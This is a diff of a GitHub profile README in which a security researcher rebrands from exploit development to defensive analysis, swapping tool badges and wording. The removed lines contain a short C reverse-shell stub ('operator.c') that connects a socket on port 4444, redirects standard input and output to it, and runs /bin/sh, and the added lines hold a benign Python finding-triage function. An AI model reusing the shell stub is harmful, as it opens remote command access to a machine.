@@ -12,7 +12,7 @@
   </pre>
 </div>
 
-<h4 align="center">Vulnerability Research  ·  Exploit Development  ·  Reverse Engineering</h4>
+<h4 align="center">Cybersecurity Analysis  ·  Vulnerability Research  ·  Threat Intelligence</h4>
 
 <p align="center">
   <img src="https://komarev.com/ghpvc/?username=shinthink&color=555555&style=flat-square" alt="Views">
@@ -25,7 +25,16 @@
 
 ### About
 
-Security researcher focused on **zero-day discovery** and **exploit development** for web applications and CMS platforms. Published multiple critical CVEs with a focus on pre-authentication attack vectors.
+Security analyst working on **vulnerability analysis**, **threat intelligence**, and **defensive research** for web applications and CMS platforms. I study root causes, assess real-world impact, and publish coordinated-disclosure write-ups that help defenders understand the risk and prioritize remediation.
+
+### What I Work On
+
+| Area | Focus |
+|---|---|
+| **Vulnerability analysis** | Root-cause review of web apps & CMS code, severity assessment, remediation guidance |
+| **Threat intelligence** | CVE tracking, exploitation signals, attacker tradecraft, advisory analysis |
+| **Detection engineering** | Turning findings into detection rules, audit checklists, and hardening baselines |
+| **Secure code review** | Source-level review of authentication, authorization, and input handling |
 
 ### Languages
 
@@ -37,44 +46,43 @@ Security researcher focused on **zero-day discovery** and **exploit development*
 <img src="https://img.shields.io/badge/MySQL-4479A1?style=flat-square&logo=mysql&logoColor=white">
 <img src="https://img.shields.io/badge/Docker-2496ED?style=flat-square&logo=docker&logoColor=white">
 
-### Tools
+### Analysis Stack
 
 <img src="https://img.shields.io/badge/Burp_Suite-FF6633?style=flat-square&logo=burpsuite&logoColor=white">
-<img src="https://img.shields.io/badge/Metasploit-222222?style=flat-square&logo=metasploit&logoColor=white">
 <img src="https://img.shields.io/badge/Ghidra-FF0000?style=flat-square&logo=ghidra&logoColor=white">
 <img src="https://img.shields.io/badge/Wireshark-1679A7?style=flat-square&logo=wireshark&logoColor=white">
 <img src="https://img.shields.io/badge/nmap-004065?style=flat-square&logo=nmap&logoColor=white">
-<img src="https://img.shields.io/badge/Kali_Linux-557C94?style=flat-square&logo=kalilinux&logoColor=white">
+<img src="https://img.shields.io/badge/Semgrep-0B7285?style=flat-square&logoColor=white">
+<img src="https://img.shields.io/badge/YARA-333333?style=flat-square&logoColor=white">
+<img src="https://img.shields.io/badge/Suricata-C8102E?style=flat-square&logoColor=white">
+<img src="https://img.shields.io/badge/Elastic-005571?style=flat-square&logo=elastic&logoColor=white">
 
 </div>
 
 ---
 
-```c
-/*
- * operator.c — no symbols, no debug info, no mercy
- * compile: gcc -s -fno-stack-protector -z execstack
- */
-#include <stdio.h>
-#include <stdlib.h>
-#include <string.h>
-#include <unistd.h>
-#include <sys/socket.h>
-#include <arpa/inet.h>
+```python
+"""triage.py — rank findings by risk, not by noise."""
 
-#define PORT 4444
+from dataclasses import dataclass
 
-void _start() {
-    int sock = socket(AF_INET, SOCK_STREAM, 0);
-    struct sockaddr_in sin = {
-        .sin_family = AF_INET,
-        .sin_port   = htons(PORT),
-        .sin_addr   = { .s_addr = INADDR_ANY },
-    };
-    connect(sock, (struct sockaddr*)&sin, sizeof(sin));
-    dup2(sock, 0); dup2(sock, 1); dup2(sock, 2);
-    execve("/bin/sh", NULL, NULL);
-}
+
+@dataclass
+class Finding:
+    id: str
+    title: str
+    cvss: float
+    known_exploited: bool = False  # CISA KEV / vendor advisory signal
+    epss: float = 0.0              # probability of exploitation in the wild
+
+
+def triage(findings: list[Finding]) -> list[Finding]:
+    """Order work by real-world risk: exploitation signal first, then severity."""
+    return sorted(
+        findings,
+        key=lambda f: (f.known_exploited, f.cvss, f.epss),
+        reverse=True,
+    )
 ```
 
 <div align="center">
@@ -82,7 +90,7 @@ void _start() {
 [![GitHub](https://img.shields.io/badge/GitHub-shinthink-181717?style=for-the-badge&logo=github)](https://github.com/shinthink)
 
 <p>
-  <sub>Research published for educational and authorized testing purposes only. CVEs under responsible disclosure.</sub>
+  <sub>Analysis and write-ups are published for defensive and educational purposes. Vulnerabilities are reported through coordinated disclosure; no weaponized code is published.</sub>
 </p>
 
 </div>
